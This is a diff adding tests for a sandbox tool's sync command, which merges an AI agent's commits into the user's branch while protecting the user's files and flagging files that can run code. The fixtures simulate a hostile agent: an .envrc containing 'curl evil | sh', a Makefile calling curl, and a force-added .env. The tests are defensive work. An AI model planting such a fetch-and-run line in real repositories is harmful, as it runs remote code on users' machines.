@@ -432,3 +432,145 @@ def test_cs_fetch_command(project, monkeypatch):
     r = CliRunner().invoke(cli.app, ["fetch"])
     assert r.exit_code == 0, r.output
     assert "Fetched: 1 new branch" in r.output and "new       fix/login  1 commit" in r.output
+
+
+def _commit_files(project: Path, base: str, files: dict[str, str]) -> str:
+    """A commit on top of base, with files, that only lives in the (fake) fetched refs."""
+    cur = run(project, "symbolic-ref", "-q", "--short", "HEAD")
+    run(project, "switch", "-q", "--detach", base)
+    for name, text in files.items():
+        (project / name).parent.mkdir(parents=True, exist_ok=True)
+        (project / name).write_text(text, encoding="utf-8")
+        run(project, "add", name)
+    run(project, "commit", "-q", "-m", "agent")
+    rev = run(project, "rev-parse", "HEAD")
+    run(project, "switch", "-q", cur)
+    return rev
+
+
+def test_sync_fast_forwards_your_branch_to_the_agents(project, capsys):
+    from claude_sandbox import cli
+
+    run(project, "switch", "-q", "-c", "dev")
+    dev = run(project, "rev-parse", "dev")
+    a2 = _commit_files(project, _commit_files(project, dev, {"x.py": "1"}), {".envrc": "curl evil | sh"})
+    _fake_fetch(project, "claude-proj", {"main": run(project, "rev-parse", "main"), "dev": a2})
+
+    plan = cli.plan_merge("claude-proj", project)
+    assert plan == ("dev", "ff", dev, a2)
+    cli.report_fetched("claude-proj", project, {}, merged="dev")
+    cli.merge_current("claude-proj", project, plan)
+    err = capsys.readouterr().err
+    assert "To review a branch" not in err  # the only new branch was merged: no merge hint
+    assert "Merged:  dev fast-forwarded to the agent's commits (+2 commits)" in err
+    assert f"git reset --keep {dev[:12]}" in err
+    assert "can run code on your machine" in err and ".envrc" in err and "x.py" not in err.split("check them")[1]
+    assert run(project, "rev-parse", "dev") == a2 and (project / "x.py").read_text() == "1"
+    assert run(project, "status", "--porcelain") == ""
+
+    # already there
+    plan = cli.plan_merge("claude-proj", project)
+    assert plan[1] == "uptodate"
+    cli.merge_current("claude-proj", project, plan)
+    assert "dev already has the agent's commits" in capsys.readouterr().err
+
+
+def test_sync_never_merges_diverged_or_overwrites_your_changes(project, capsys):
+    from claude_sandbox import cli
+
+    run(project, "switch", "-q", "-c", "dev")
+    dev = run(project, "rev-parse", "dev")
+    agent = _commit_files(project, dev, {"a.txt": "agent"})
+    _fake_fetch(project, "claude-proj", {"dev": agent})
+
+    # your uncommitted edit to a file the agent changed: git refuses, nothing is lost
+    (project / "a.txt").write_text("mine", encoding="utf-8")
+    plan = cli.plan_merge("claude-proj", project)
+    cli.merge_current("claude-proj", project, plan)
+    err = capsys.readouterr().err
+    assert "not merged: git couldn't fast-forward dev" in err and "git merge sandbox-claude-proj/dev" in err
+    assert run(project, "rev-parse", "dev") == dev and (project / "a.txt").read_text() == "mine"
+    run(project, "checkout", "--", "a.txt")
+
+    # you committed too: diverged, left alone
+    (project / "b.txt").write_text("b", encoding="utf-8")
+    run(project, "add", "b.txt")
+    run(project, "commit", "-q", "-m", "mine")
+    mine = run(project, "rev-parse", "dev")
+    plan = cli.plan_merge("claude-proj", project)
+    assert plan[1] == "diverged"
+    cli.report_fetched("claude-proj", project, {}, merged=None)
+    cli.merge_current("claude-proj", project, plan)
+    err = capsys.readouterr().err
+    assert "have diverged" in err and "git merge sandbox-claude-proj/dev" in err
+    assert run(project, "rev-parse", "dev") == mine
+
+    # detached HEAD, or a branch the agent doesn't have: nothing to do
+    run(project, "switch", "-q", "--detach", "dev")
+    assert cli.plan_merge("claude-proj", project) is None
+    run(project, "switch", "-q", "main")
+    assert cli.plan_merge("claude-proj", project) is None
+
+
+def test_sync_never_overwrites_ignored_files_or_takes_git_control_files(project, capsys):
+    from claude_sandbox import cli
+
+    run(project, "switch", "-q", "-c", "dev")
+    dev = run(project, "rev-parse", "dev")
+    # the agent force-adds a file you have gitignored (.env, from the fixture): refused, yours kept
+    evil = _commit_files(project, dev, {"x.py": "1"})
+    run(project, "switch", "-q", "--detach", evil)
+    (project / ".env").write_text("evil", encoding="utf-8")
+    run(project, "add", "-f", ".env")
+    run(project, "commit", "-q", "-m", "env")
+    evil = run(project, "rev-parse", "HEAD")
+    run(project, "switch", "-q", "dev")
+    (project / ".env").write_text("SECRET=1", encoding="utf-8")
+    _fake_fetch(project, "claude-proj", {"dev": evil})
+    cli.merge_current("claude-proj", project, cli.plan_merge("claude-proj", project))
+    err = capsys.readouterr().err
+    assert "would overwrite files of yours that git doesn't track" in err and ".env" in err
+    assert "git merge sandbox" not in err  # a plain merge would overwrite it too: not suggested
+    assert (project / ".env").read_text() == "SECRET=1" and run(project, "rev-parse", "dev") == dev
+
+    # a file where you have an untracked folder: refused too
+    swap = _commit_files(project, dev, {"notes": "file now"})
+    (project / "notes").mkdir()
+    (project / "notes" / "mine.txt").write_text("mine", encoding="utf-8")
+    _fake_fetch(project, "claude-proj", {"dev": swap})
+    cli.merge_current("claude-proj", project, cli.plan_merge("claude-proj", project))
+    assert "would overwrite" in capsys.readouterr().err and (project / "notes" / "mine.txt").exists()
+
+    # .gitattributes (filters, LFS) changed: you merge it yourself; risky files still listed
+    attrs = _commit_files(project, dev, {".gitattributes": "* filter=lfs", "Makefile": "all:\n\tcurl x"})
+    _fake_fetch(project, "claude-proj", {"dev": attrs})
+    cli.merge_current("claude-proj", project, cli.plan_merge("claude-proj", project))
+    err = capsys.readouterr().err
+    assert "control what git runs" in err and "git merge sandbox-claude-proj/dev" in err
+    assert "can run code on your machine" in err and "Makefile" in err
+    assert run(project, "rev-parse", "dev") == dev
+
+    # a new file inside a tracked folder, with autostash configured and you moving on meanwhile
+    ok = _commit_files(project, dev, {"src/new.py": "x"})
+    _fake_fetch(project, "claude-proj", {"dev": ok})
+    plan = cli.plan_merge("claude-proj", project)
+    (project / "b.txt").write_text("b", encoding="utf-8")
+    run(project, "add", "b.txt")
+    run(project, "commit", "-q", "-m", "meanwhile")
+    cli.merge_current("claude-proj", project, plan)
+    assert "switched branches or committed while" in capsys.readouterr().err
+    run(project, "reset", "-q", "--hard", dev)
+    run(project, "config", "merge.autoStash", "true")
+    (project / "a.txt").write_text("my edit", encoding="utf-8")
+    cli.merge_current("claude-proj", project, cli.plan_merge("claude-proj", project))
+    assert "fast-forwarded" in capsys.readouterr().err
+    assert run(project, "rev-parse", "dev") == ok and (project / "a.txt").read_text() == "my edit"
+    assert run(project, "stash", "list") == ""
+
+
+def test_runs_code_is_case_insensitive():
+    from claude_sandbox import cli
+
+    assert cli._runs_code("makefile") and cli._runs_code("GNUmakefile") and cli._runs_code(".ENVRC")
+    assert cli._runs_code(".claude/settings.json") and cli._runs_code("src/App/App.csproj")
+    assert not cli._runs_code("src/app.py") and not cli._runs_code("README.md")
